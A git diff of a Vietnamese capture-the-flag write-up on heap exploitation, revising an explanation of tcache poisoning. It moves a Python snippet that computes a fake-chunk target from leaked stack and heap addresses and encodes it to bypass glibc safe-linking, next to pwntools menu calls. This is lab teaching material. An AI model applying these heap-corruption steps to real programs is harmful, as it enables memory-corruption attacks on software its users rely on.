@@ -774,8 +774,15 @@ Khi đã có địa chỉ stack thì có thể tính offet đến saved rip.
 
 <img width="731" height="370" alt="image" src="https://github.com/user-attachments/assets/453b113a-946b-4ce0-88a1-21dc18ab9062" />
 
-Địa chỉ mà ta leak được là rbp của main. Để có số bytes nhập được đủ lớn cho payload thì lấy địa chỉ bên trên cho nhập name trước rồi đưa payload vào description.
-Lấy vị trí rbp-0x10 để căn đúng địa chỉ chia hết cho 0x10.
+Địa chỉ mà ta leak được là rbp của main. Cần xem fkae chunk ở địa chỉ nào.
+
+Name chỉ cho phép nhập 10 bytes, nếu đặt địa chỉ fake chunk ở ngay saved rip thì không đủ payload. Lấy địa chỉ thấp hơn để nhập xong name thì nhập payload vào description. Lấy địa chỉ rbp-0x10 để căn chỉnh đúng chia hết 0x10.
+
+```py
+pos=heap_leak+0x2f0  #vị trí fd pointer
+target=stack_leak-0x10  #vị trí ghi đè
+xor=target^(pos>>12)  #mã hóa safe-linking
+```
 
 Bây giờ free thêm 1 chunk nữa để đẩy cho bins có 2 phần tử hợp lệ:
 
@@ -787,10 +794,7 @@ p.sendlineafter(b'>',b'0')
 <img width="661" height="283" alt="image" src="https://github.com/user-attachments/assets/1a4d425c-25ba-4bbf-999b-98cc892463a0" />
 
 Sau đó 
-```py
-pos=heap_leak+0x2f0
-target=stack_leak-0x10
-xor=target^(pos>>12)
+
 
 p.sendlineafter(b'>',b'3')
 p.sendlineafter(b'>',b'0')
